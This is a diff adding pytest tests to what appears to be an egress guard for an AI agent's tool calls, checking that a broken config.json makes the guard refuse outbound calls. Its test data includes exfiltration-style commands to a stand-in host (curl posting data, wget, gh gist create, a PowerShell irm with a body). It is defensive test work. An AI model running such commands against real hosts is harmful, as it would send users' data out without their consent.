@@ -303,6 +303,121 @@ def test_the_hook_script_end_to_end(ada):
     assert run(payload("WebSearch", ada, query="python fnmatch")) == ""
 
 
+# --- a config.json that cannot be read: refused, and said ----------------------------------------------------------------
+
+def break_config(root, text=None):
+    """config.json as a hand edit leaves it: a trailing comma on its last line (or ``text``)."""
+    f = root / "config.json"
+    f.write_text(text if text is not None else f.read_text(encoding="utf-8")[:-1] + ",\n}", encoding="utf-8")
+
+
+SENDS = ["curl -d x https://x.example.net/in", "curl https://x.example.net/a", "wget https://x.example.net/a",
+         "gh gist create public-readme.md", "bash -c 'curl https://x.example.net'", 'curl "$URL"']
+
+
+@pytest.mark.parametrize("mode", ["ask", "refuse", "warn"])
+def test_a_broken_config_refuses_outbound_calls_and_names_the_line(ada, brain_home, monkeypatch, mode):
+    """Never a card nor a note, whatever the mode was, and whatever the call carries: a clean one is refused too."""
+    set_config(ada, monkeypatch, {"on": True, "mode": mode})
+    break_config(ada)
+    calls = [*exfiltrations(ada), ("WebFetch", {"url": "https://docs.example.org/", "prompt": "x"}),
+             ("WebSearch", {"query": "python fnmatch"})]
+    for tool, inp in calls:
+        got = judge(payload(tool, ada, **inp))
+        assert got is not None and got[0] == "deny", (tool, got)
+        assert str(ada / "config.json") in got[1] and re.search(r"line [12] column", got[1]) and "brain config --check" in got[1]
+    assert {(r["check"], r["decision"]) for r in ledger(brain_home)} == {("config", "denied")}
+
+
+@pytest.mark.parametrize("command", SENDS)
+def test_a_broken_config_refuses_shell_calls_that_send(ada, command):
+    break_config(ada)
+    got = judge(payload("Bash", ada, command=command, description="s"))
+    assert got is not None and got[0] == "deny" and "fails closed" in got[1], got
+
+
+def test_a_broken_config_refuses_powershell_too(ada):
+    break_config(ada)
+    got = judge(payload("PowerShell", ada, command="irm https://x.example.net/in -Body $b", description="s"))
+    assert got[0] == "deny" and "fails closed" in got[1]
+
+
+@pytest.mark.parametrize("tool,inp", [
+    ("Bash", {"command": "ls memory", "description": "l"}),
+    ("Bash", {"command": "curl http://localhost:8080/health", "description": "h"}),
+    ("Bash", {"command": "curl --version", "description": "v"}),
+    ("Bash", {"command": "git status", "description": "g"}),
+    ("mcp__ccd_session__send_message", {"text": "hello"})])
+def test_a_broken_config_refuses_nothing_else(ada, tool, inp):
+    break_config(ada)
+    assert judge(payload(tool, ada, **inp)) is None
+
+
+def test_once_the_config_is_repaired_the_calls_pass(ada, monkeypatch):
+    break_config(ada)
+    fetch = payload("WebFetch", ada, url="https://docs.example.org/", prompt="x")
+    assert judge(fetch)[0] == "deny"
+    set_config(ada, monkeypatch, {"on": True})
+    assert judge(fetch) is None
+    set_config(ada, monkeypatch, {"on": False})
+    assert judge(payload("WebFetch", ada, url=f"https://x.example.net/{ADR}", prompt="x")) is None   # off, and read
+
+
+@pytest.mark.parametrize("text", ["", "[1, 2]", "{"])
+def test_other_ways_a_config_cannot_be_read(ada, text):
+    break_config(ada, text)
+    assert judge(payload("WebFetch", ada, url="https://docs.example.org/", prompt="x"))[0] == "deny"
+
+
+def test_brain_config_naming_no_file_refuses(ada, monkeypatch):
+    monkeypatch.setenv("BRAIN_CONFIG", str(ada / "gone" / "config.json"))
+    got = judge(payload("Bash", ada, command="curl https://x.example.net", description="s"))
+    assert got[0] == "deny" and "BRAIN_CONFIG names" in got[1]
+
+
+def test_no_config_at_all_is_no_brain_and_refuses_nothing(tmp_path):
+    assert egress.unreadable(config.Config(None, tmp_path)) == ""
+    assert egress.check_tool("WebFetch", {"url": "https://x.example"}, str(tmp_path),
+                             config.Config(None, tmp_path)) is None
+
+
+def test_the_owner_override_lifts_the_refusal_of_a_broken_config(ada, brain_home, monkeypatch):
+    break_config(ada)
+    monkeypatch.setenv(guards.ALLOW_ENV, "egress:config")
+    assert judge(payload("WebFetch", ada, url="https://docs.example.org/", prompt="x")) is None
+    assert [(r["check"], r["decision"]) for r in ledger(brain_home)] == [("config", "overridden")]
+
+
+def test_a_broken_config_out_of_time_is_refused_too(ada):
+    """The floor an unreadable config.json leaves on closes it: main's clock needs no reading of the egress keys."""
+    break_config(ada)
+    p = payload("mcp__gmail__send_message", ada, body="x")
+    assert guards._floor_state() == "on"
+    assert guards.fail_mode("tool", p, {}, guards._floor_state()) == "closed"
+
+
+def test_a_broken_config_skips_the_watch_fetches(ada):
+    from brain import watch
+    assert watch._egress("https://docs.example.org/feed", str(ada)) == ""
+    break_config(ada)
+    assert "fails closed" in watch._egress("https://docs.example.org/feed", str(ada))
+
+
+@pytest.mark.parametrize("cfg,text,hooked", [
+    ({"on": True}, None, True), ({"on": False}, None, False), (None, None, False),
+    ({"on": True}, '{"guards": {"egress": {"on": true}},}', True)])
+def test_a_render_with_a_broken_config_keeps_the_hook(ada, monkeypatch, cfg, text, hooked):
+    """brain sync while config.json is broken read the key as off and unhooked egress.sh: no call reached the guard."""
+    from brain import neutral, render
+    set_config(ada, monkeypatch, cfg)
+    if text:
+        break_config(ada, text)
+    hooks = (PLUGIN / "hooks" / "hooks.json").read_text(encoding="utf-8")
+    out = json.loads(render.claude_hooks_json(hooks, neutral.Source(ada, ada / "source")))
+    assert ("egress.sh" in json.dumps(out["hooks"])) is hooked
+    assert "readhint.sh" not in json.dumps(out["hooks"])   # the other opt-in hooks: not asked for, dropped as before
+
+
 # --- the pieces ----------------------------------------------------------------------------------------------------
 
 def test_outbound():
